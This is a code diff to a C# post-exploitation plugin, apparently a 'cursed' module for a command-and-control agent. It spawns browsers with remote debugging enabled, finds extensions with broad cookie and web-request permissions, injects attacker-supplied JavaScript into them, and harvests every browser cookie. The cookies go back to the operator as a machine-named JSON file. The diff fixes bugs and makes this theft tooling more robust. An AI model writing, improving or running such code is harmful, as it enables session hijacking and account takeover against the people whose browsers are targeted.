@@ -1,4 +1,5 @@
-﻿using Agent.Interfaces;
+﻿using System.Collections.Concurrent;
+using Agent.Interfaces;
 using System.Text.Json;
 using Agent.Models;
 using Agent.Utilities;
@@ -16,7 +17,7 @@ namespace Agent
         private readonly List<string> main_v3_permissions = new List<string> { "webRequest", "cookies", "storage", "declarativeNetRequest" };
         private readonly List<string> main_v3_host_permissions = new List<string> { "<all_urls>" };
         private readonly List<string> alt_permissions = new List<string> { "http://*/*", "https://*/*", "webRequest", "webRequestBlocking" };
-        private Dictionary<string, string> cookiesOut = new Dictionary<string, string>();
+        private ConcurrentDictionary<string, string> cookiesOut = new ConcurrentDictionary<string, string>();
         private CursedConfig config { get; set; }
 
         public Plugin(IMessageManager messageManager, IAgentConfig config, ILogger logger, ITokenManager tokenManager, ISpawner spawner, IPythonManager pythonManager)
@@ -25,9 +26,24 @@ namespace Agent
             this.messageManager = messageManager;
             this.spawner = spawner;
         }
-        public async Task Execute(ServerJob job)
+        public Task Execute(ServerJob job)
         {
-            CursedArgs args = JsonSerializer.Deserialize<CursedArgs>(job.task.parameters);
+            CursedArgs? args;
+            try
+            {
+                args = JsonSerializer.Deserialize<CursedArgs>(job.task.parameters);
+            }
+            catch (Exception e)
+            {
+                messageManager.WriteLine($"Failed to parse arguments: {e.Message}", job.task.id, true, "error");
+                return Task.CompletedTask;
+            }
+
+            if (args is null)
+            {
+                messageManager.WriteLine("Invalid parameters.", job.task.id, true, "error");
+                return Task.CompletedTask;
+            }
 
             if (args.debug_port > 0)
             {
@@ -44,16 +60,18 @@ namespace Agent
                 this.config.payload = args.payload;
             }
 
-            if (string.IsNullOrEmpty(args.target))
+            if (!string.IsNullOrEmpty(args.target))
             {
                 this.config.target = args.target;
             }
+
+            return Task.CompletedTask;
         }
-        public async Task HandleNextMessage(ServerTaskingResponse response)
+        public Task HandleNextMessage(ServerTaskingResponse response)
         {
-            if (!this.cookiesOut.ContainsKey(response.task_id))
+            if (response is null || !this.cookiesOut.TryRemove(response.task_id, out var cookieData))
             {
-                return;
+                return Task.CompletedTask;
             }
 
             DownloadTaskResponse dr = new DownloadTaskResponse()
@@ -66,99 +84,121 @@ namespace Agent
                     filename = $"{Environment.MachineName}-cookies.json",
                     host = "",
                     chunk_num = 1,
-                    chunk_data = Misc.Base64Encode(this.cookiesOut[response.task_id]),
+                    chunk_data = Misc.Base64Encode(cookieData),
                     file_id = response.file_id,
                 },
             };
 
             this.messageManager.AddTaskResponse(dr.ToJson());
-
-            this.cookiesOut.Remove(response.task_id);
+            return Task.CompletedTask;
         }
-        public async void Interact(InteractMessage message)
+        public void Interact(InteractMessage message)
         {
-            string user_input = Misc.Base64Decode(message.data).TrimEnd(Environment.NewLine.ToCharArray());
-            var inputParts = Misc.SplitCommandLine(user_input);
-            switch (inputParts[0])
+            if (message is null)
             {
-                case "cursed":
-                    this.Cursed(this.config.payload, message.task_id);
-                    break;
-                case "cookies":
-                    this.TryGetCookies(message.task_id);
-                    break;
-                case "get":
-                    if (inputParts.Length < 2)
-                        this.GetValue("", message.task_id);
-                    else
-                        this.GetValue(inputParts[1], message.task_id);
-                    break;
-                case "set":
-                    string value = String.Empty;
-                    if (inputParts.Length > 3)
-                        value = string.Join(" ", inputParts, 2, inputParts.Length - 2);
-                    else
-                        value = inputParts[2].TrimStart('"').TrimEnd('"');
+                return;
+            }
 
-                    //string args = string.Join(" ", inputParts, 2, inputParts.Length -1);
-                    this.SetConfig(inputParts[1], value, message.task_id);
-                    break;
-                case "extensions":
-                    var extensions = GetExtensions(this.config, message.task_id);
-                    ReturnOutput(JsonSerializer.Serialize(extensions), message.task_id);
-                    break;
-                case "inject-js":
-                    if (inputParts.Count() < 3)
-                    {
-                        ReturnOutput("Please specify both an ID and a payload", message.task_id);
+            _ = Task.Run(() => HandleInteractAsync(message));
+        }
+        private async Task HandleInteractAsync(InteractMessage message)
+        {
+            try
+            {
+                string user_input = Misc.Base64Decode(message.data).TrimEnd(Environment.NewLine.ToCharArray());
+                var inputParts = Misc.SplitCommandLine(user_input);
+                if (inputParts.Length == 0)
+                {
+                    return;
+                }
+
+                switch (inputParts[0])
+                {
+                    case "cursed":
+                        await this.CursedAsync(this.config.payload, message.task_id);
                         break;
-                    }
-
-                    var res = InjectJs(inputParts[1], inputParts[2], config, message.task_id);
-                    break;
-                case "spawn":
-
-                    if (inputParts.Length < 2)
-                    {
-                        ReturnOutput("Please specify a browser.", message.task_id);
+                    case "cookies":
+                        await this.TryGetCookiesAsync(message.task_id);
                         break;
-                    }
-
-                    if (!Spawn(inputParts[1], user_input, message.task_id))
-                    {
-                        ReturnOutput($"Failed to spawn {inputParts[1]}", message.task_id);
+                    case "get":
+                        if (inputParts.Length < 2)
+                            this.GetValue("", message.task_id);
+                        else
+                            this.GetValue(inputParts[1], message.task_id);
                         break;
-                    }
-                    ReturnOutput($"{inputParts[1]} spawned and listening on port {this.config.debug_port}", message.task_id);
-                    break;
-                case "exit":
-                    this.config = new CursedConfig();
-                    this.messageManager.AddInteractMessage(new InteractMessage()
-                    {
-                        task_id = message.task_id,
-                        data = Misc.Base64Encode("Exited."),
-                        message_type = InteractiveMessageType.Exit,
-                    });
-                    break;
-                case "help":
-                    this.messageManager.AddInteractMessage(new InteractMessage()
-                    {
-                        task_id = message.task_id,
-                        data = Misc.Base64Encode(CommandParser.GetHelpText() + Environment.NewLine),
-                        message_type = InteractiveMessageType.Output,
-                    });
-                    break;
+                    case "set":
+                        if (inputParts.Length < 3)
+                        {
+                            ReturnOutput("Usage: set <property> <value>", message.task_id);
+                            break;
+                        }
+                        string value = inputParts.Length > 3
+                            ? string.Join(" ", inputParts, 2, inputParts.Length - 2)
+                            : inputParts[2].TrimStart('"').TrimEnd('"');
+                        this.SetConfig(inputParts[1], value, message.task_id);
+                        break;
+                    case "extensions":
+                        var extensions = await GetExtensionsAsync(this.config, message.task_id);
+                        ReturnOutput(JsonSerializer.Serialize(extensions), message.task_id);
+                        break;
+                    case "inject-js":
+                        if (inputParts.Length < 3)
+                        {
+                            ReturnOutput("Please specify both an ID and a payload", message.task_id);
+                            break;
+                        }
+
+                        var res = await InjectJsAsync(inputParts[1], inputParts[2], config, message.task_id);
+                        if (!string.IsNullOrEmpty(res))
+                        {
+                            ReturnOutput(res, message.task_id);
+                        }
+                        break;
+                    case "spawn":
+                        if (inputParts.Length < 2)
+                        {
+                            ReturnOutput("Please specify a browser.", message.task_id);
+                            break;
+                        }
+
+                        if (!await SpawnAsync(inputParts[1], user_input, message.task_id))
+                        {
+                            ReturnOutput($"Failed to spawn {inputParts[1]}", message.task_id);
+                            break;
+                        }
+                        ReturnOutput($"{inputParts[1]} spawned and listening on port {this.config.debug_port}", message.task_id);
+                        break;
+                    case "exit":
+                        this.config = new CursedConfig();
+                        this.messageManager.AddInteractMessage(new InteractMessage()
+                        {
+                            task_id = message.task_id,
+                            data = Misc.Base64Encode("Exited."),
+                            message_type = InteractiveMessageType.Exit,
+                        });
+                        break;
+                    case "help":
+                        this.messageManager.AddInteractMessage(new InteractMessage()
+                        {
+                            task_id = message.task_id,
+                            data = Misc.Base64Encode(CommandParser.GetHelpText() + Environment.NewLine),
+                            message_type = InteractiveMessageType.Output,
+                        });
+                        break;
+                }
+            }
+            catch (Exception e)
+            {
+                ReturnOutput($"Error: {e.Message}", message.task_id);
             }
         }
-        private void Cursed(string payload, string task_id)
+        private async Task CursedAsync(string payload, string task_id)
         {
-            //Parse for chosen browser
             ReturnOutput("[+] Getting extensions", task_id);
-            var extensions = GetExtensions(this.config, task_id);
+            var extensions = await GetExtensionsAsync(this.config, task_id);
 
             if (extensions.Count <= 0)
             {
-                //No extensions installed
                 ReturnOutput("[!] No extensions found", task_id);
                 return;
             }
@@ -169,7 +209,7 @@ namespace Agent
 
             foreach (var extension in extensions)
             {
-                var manifest = GetManifestFromExtension(extension, task_id);
+                var manifest = await GetManifestFromExtensionAsync(extension, task_id);
                 if (manifest is null)
                 {
                     continue;
@@ -182,7 +222,7 @@ namespace Agent
                     continue;
                 }
 
-                if (Misc.CheckListValues(permissions, main_permissions) || Misc.CheckListValues(alt_permissions, permissions))
+                if (Misc.CheckListValues(permissions, main_permissions) || Misc.CheckListValues(permissions, alt_permissions))
                 {
                     extensionCandidates.Add(extension);
                 }
@@ -209,7 +249,8 @@ namespace Agent
             ReturnOutput("[+] Injecting our payload", task_id);
             foreach (var extension in extensionCandidates)
             {
-                if (TryInjectJs(extension, payload, task_id, out var response))
+                var (injected, response) = await TryInjectJsAsync(extension, payload, task_id);
+                if (injected)
                 {
                     ReturnOutput("[+] Succesfully injected payload.", task_id);
 
@@ -221,23 +262,23 @@ namespace Agent
                 }
 
                 ReturnOutput("[!] Failed to inject payload.", task_id);
-                
+
                 if (this.config.debug)
                 {
                     ReturnOutput(response, task_id);
                 }
             }
         }
-        private bool TryGetCookies(string task_id)
+        private async Task<bool> TryGetCookiesAsync(string task_id)
         {
-            List<ChromeJsonObject> extensions = GetEverything(this.config, task_id);
+            List<ChromeJsonObject> extensions = await GetEverythingAsync(this.config, task_id);
 
             if (extensions.Count == 0)
             {
                 return false;
             }
 
-            string response = InjectGetAllCookies(extensions.First(), task_id);
+            string response = await InjectGetAllCookiesAsync(extensions.First(), task_id);
 
             if (this.config.debug)
             {
@@ -250,26 +291,29 @@ namespace Agent
                 return false;
             }
 
-            JsonDocument responseJsonDocument = JsonDocument.Parse(response);
-            JsonElement responseRoot = responseJsonDocument.RootElement;
-
-            //Todo remove cookies element, and maybe remove samesite values?
-            if (responseRoot.TryGetProperty("result", out JsonElement resultElement))
+            try
             {
-                //Strip outer edge, leaving only the good inside
-                ReturnOutput("[+] Returning parsed cookies file", task_id);
-                this.cookiesOut.Add(task_id, resultElement.GetRawText());
-                StartSendFile(task_id);
-                return true;
+                using JsonDocument responseJsonDocument = JsonDocument.Parse(response);
+                JsonElement responseRoot = responseJsonDocument.RootElement;
+
+                if (responseRoot.TryGetProperty("result", out JsonElement resultElement))
+                {
+                    ReturnOutput("[+] Returning parsed cookies file", task_id);
+                    this.cookiesOut[task_id] = resultElement.GetRawText();
+                    StartSendFile(task_id);
+                    return true;
+                }
+            }
+            catch
+            {
             }
 
-            //Something fucked up, so just return the raw response
             ReturnOutput("[!] Failed to parse cookies, returning raw output", task_id);
-            this.cookiesOut.Add(task_id, response);
+            this.cookiesOut[task_id] = response;
             StartSendFile(task_id);
             return false;
         }
-        private bool Spawn(string choice, string full_cmdline, string task_id)
+        private async Task<bool> SpawnAsync(string choice, string full_cmdline, string task_id)
         {
             string commandline = string.Empty;
 
@@ -304,12 +348,11 @@ namespace Agent
 
                 if (string.IsNullOrEmpty(location))
                 {
-                    ReturnOutput("[!] Failed to find executable locatino.", task_id);
+                    ReturnOutput("[!] Failed to find executable location.", task_id);
                     return false;
                 }
                 commandline = $"{location} --remote-debugging-port={this.config.debug_port}";
             }
-
 
             SpawnOptions opts = new SpawnOptions()
             {
@@ -320,7 +363,7 @@ namespace Agent
                 parent = this.config.parent
             };
 
-            return spawner.Spawn(opts).Result;
+            return await spawner.Spawn(opts);
         }
         private void SetConfig(string choice, string value, string task_id)
         {
@@ -382,7 +425,7 @@ namespace Agent
                     {
                         if (prop.GetValue(config) is null)
                         {
-                            ReturnOutput($"{prop.Name}: <empty>", "");
+                            ReturnOutput($"{prop.Name}: <empty>", task_id);
                         }
                         else
                         {
